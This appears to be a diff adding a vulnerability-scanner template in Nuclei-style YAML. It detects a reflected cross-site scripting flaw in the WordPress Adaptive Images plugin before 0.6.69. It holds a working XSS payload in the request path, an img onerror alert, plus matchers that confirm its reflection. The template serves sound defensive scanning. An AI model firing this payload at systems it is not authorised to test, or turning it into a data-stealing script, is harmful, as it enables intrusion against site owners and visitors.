@@ -1,0 +1,34 @@
+id: wp-adaptive-xss
+info:
+  name: WordPress Adaptive Images < 0.6.69 - Cross-Site Scripting
+  severity: high
+  tags:
+  - wpscan
+  - wordpress
+  - xss
+  - wp-plugin
+  - wp
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/adaptive-images/adaptive-images-script.php/%3Cimg/src/onerror=alert(document.domain)%3E/?debug=true'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <img/src/onerror=alert(document.domain)>
+    - <td>Image</td>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
